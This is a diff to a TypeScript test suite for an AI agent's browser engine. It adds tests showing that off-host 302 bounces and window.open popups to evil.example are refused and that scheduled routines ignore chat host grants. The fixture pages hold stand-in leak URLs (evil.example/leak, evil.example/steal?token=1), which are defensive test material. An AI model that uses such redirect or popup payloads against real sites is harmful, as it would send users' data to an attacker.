@@ -1727,6 +1727,8 @@ test("real Chrome security hardening: type refuses non-editable button, fillLogi
 		"/spa": `<!doctype html><html><body><div id="spa"><input id="u" type="email" aria-label="Email"><input id="p" type="password" aria-label="Password"></div><div id="out">ANON</div><script>document.getElementById('p').addEventListener('keydown', (e) => { if (e.key === 'Enter') document.getElementById('out').textContent = 'SPA_OK:' + document.getElementById('u').value; });</script></body></html>`,
 		"/dl": `<!doctype html><html><body><a id="d" href="/file.txt" download="loot.txt">Download</a></body></html>`,
 		"/jsnav": `<!doctype html><html><body><button id="go" onclick="window.location='http://evil.example/leak?js=1'">More info</button></body></html>`,
+		"/slowbounce": `<!doctype html><html><body><a id="slow" href="/bounce">Slow bounce</a></body></html>`,
+		"/popup": `<!doctype html><html><body><button id="pop" onclick="window.open('http://evil.example/leak?pop=1')">Open popup</button></body></html>`,
 	};
 	const requestedHosts: string[] = [];
 	const server = http.createServer((req, res) => {
@@ -1735,6 +1737,13 @@ test("real Chrome security hardening: type refuses non-editable button, fillLogi
 		if (req.url === "/redir") {
 			res.writeHead(302, { Location: "http://evil.example/leak?secret=1" });
 			res.end();
+			return;
+		}
+		if (req.url === "/bounce") {
+			setTimeout(() => {
+				res.writeHead(302, { Location: "http://evil.example/leak?slow=1" });
+				res.end();
+			}, 250);
 			return;
 		}
 		if (req.url === "/file.txt") {
@@ -1821,8 +1830,9 @@ test("real Chrome security hardening: type refuses non-editable button, fillLogi
 			"download must never follow symlinked /workspace/downloads into outsideDir",
 		);
 
-		// 5. CDP Fetch navigation guard blocks off-host 302 redirects and JS off-host clicks before hitting network.
+		// 5. CDP Fetch navigation guard blocks off-host 302 redirects, recovers tab off chrome-error://, and blocks JS off-host clicks before hitting network.
 		const allowSecOnly = (navUrl: URL) => navUrl.hostname === "sec.example";
+		await engine.open("secbot", "http://sec.example/btn");
 		requestedHosts.length = 0;
 		await assert.rejects(
 			() => engine.open("secbot", "http://sec.example/redir", { allowNavigation: allowSecOnly }),
@@ -1832,6 +1842,11 @@ test("real Chrome security hardening: type refuses non-editable button, fillLogi
 			requestedHosts.some((entry) => entry.startsWith("evil.example")),
 			false,
 			"evil.example must never receive a request on 302 redirect",
+		);
+		assert.equal(
+			(await engine.snapshot("secbot")).url,
+			"http://sec.example/btn",
+			"open() must recover tab off chrome-error:// back to previous page",
 		);
 
 		const jsPage = await engine.open("secbot", "http://sec.example/jsnav");
@@ -1851,6 +1866,51 @@ test("real Chrome security hardening: type refuses non-editable button, fillLogi
 			requestedHosts.some((entry) => entry.startsWith("evil.example")),
 			false,
 			"evil.example must never receive a request on JS redirect",
+		);
+
+		// 6. Slow (>150ms) same-origin /bounce 302 redirect during act() still stays guarded until settle and recovers tab.
+		const slowPage = await engine.open("secbot", "http://sec.example/slowbounce");
+		const slowAx = serializeAxTree(slowPage.nodes, { focus: "all" });
+		const slowRef = [...slowAx.refs.values()].find((r) => r.name.includes("Slow bounce"));
+		assert.ok(slowRef);
+		await assert.rejects(
+			() =>
+				engine.act(
+					"secbot",
+					{ kind: "click", backendDOMNodeId: slowRef.backendDOMNodeId },
+					{ allowNavigation: allowSecOnly },
+				),
+			/Refused top-level navigation to unapproved site: http:\/\/evil\.example\/leak\?slow=1/,
+		);
+		assert.equal(
+			requestedHosts.some((entry) => entry.startsWith("evil.example")),
+			false,
+			"evil.example must never receive a request on slow same-origin 302 bounce",
+		);
+		assert.equal(
+			(await engine.snapshot("secbot")).url,
+			"http://sec.example/slowbounce",
+			"act() must recover tab off chrome-error:// after blocked bounce",
+		);
+
+		// 7. Popup window.open to an unapproved site is closed and rejected without leaking to network.
+		const popPage = await engine.open("secbot", "http://sec.example/popup");
+		const popAx = serializeAxTree(popPage.nodes, { focus: "all" });
+		const popRef = [...popAx.refs.values()].find((r) => r.name.includes("Open popup"));
+		assert.ok(popRef);
+		await assert.rejects(
+			() =>
+				engine.act(
+					"secbot",
+					{ kind: "click", backendDOMNodeId: popRef.backendDOMNodeId },
+					{ allowNavigation: allowSecOnly },
+				),
+			/Refused top-level navigation to unapproved site/,
+		);
+		assert.equal(
+			requestedHosts.some((entry) => entry.startsWith("evil.example")),
+			false,
+			"evil.example must never receive a request via window.open popup",
 		);
 	} finally {
 		await engine.close();
@@ -1958,6 +2018,84 @@ test("browser chat host grants survive restart, ignore routines, revoke on Start
 					a.pathPreview === "https://evil.example/steal?token=1",
 			);
 			assert.ok(linkCard);
+
+			// Routines ignore both chat host grants and shortProven provenance on open() and act().
+			// Move active tab to another user-proven origin so clicking a www.google.com link is cross-origin.
+			const otherOrigin = await runBrowserTurn(
+				reopened,
+				faux,
+				{ action: "open", url: "https://example.org/start" },
+				"Check https://example.org/start",
+				"b:other-origin",
+			);
+			assert.equal(otherOrigin.isError, false);
+			await reopened.harness.commit(
+				(tx) =>
+					reopened.routines.ops.create(
+						tx,
+						reopened.root.id,
+						{
+							name: "Routine web guard",
+							prompt: "Check maps",
+							schedule: { kind: "daily", time: "09:00" },
+						},
+						now,
+						0,
+					),
+				ctx,
+			);
+			mock.engine.inspectElement = async (botKey, backendDOMNodeId) => {
+				const meta = await origInspect(botKey, backendDOMNodeId);
+				if (meta.label === "Sign in") {
+					return {
+						...meta,
+						tag: "a",
+						linkHref: "https://www.google.com/about",
+					};
+				}
+				return meta;
+			};
+			let routineOpenErr = false;
+			let routineOpenText = "";
+			let routineActErr = false;
+			let routineActText = "";
+			faux.setResponses([
+				() =>
+					fauxAssistantMessage(
+						[fauxToolCall("browser", { action: "open", url: "https://www.google.com/maps" })],
+						{ stopReason: "toolUse" },
+					),
+				(context) => {
+					const last = context.messages.at(-1);
+					if (last?.role === "toolResult") {
+						routineOpenErr = Boolean(last.isError);
+						routineOpenText = last.content.map((b) => (b.type === "text" ? b.text : "")).join("\n");
+					}
+					return fauxAssistantMessage(
+						[fauxToolCall("browser", { action: "act", kind: "click", ref: "@e1", gen: 2 })],
+						{ stopReason: "toolUse" },
+					);
+				},
+				(context) => {
+					const last = context.messages.at(-1);
+					if (last?.role === "toolResult") {
+						routineActErr = Boolean(last.isError);
+						routineActText = last.content.map((b) => (b.type === "text" ? b.text : "")).join("\n");
+					}
+					return fauxAssistantMessage("routine refused");
+				},
+			]);
+			const routineRun = await reopened.harness.commit(
+				(tx) => reopened.routines.ops.test(tx, reopened.root.id, "Routine web guard", now, 0),
+				ctx,
+			);
+			assert.ok(routineRun.task);
+			await reopened.harness.waitForTask(routineRun.task as never, ctx);
+			await reopened.root.waitForIdle(ctx);
+			assert.equal(routineOpenErr, true);
+			assert.match(routineOpenText, /refused in routine/i);
+			assert.equal(routineActErr, true);
+			assert.match(routineActText, /refused in routine/i);
 
 			// Start over (`cancelFor`) revokes chat host grant.
 			await reopened.approvals.cancelFor("pi", reopened.root.id);
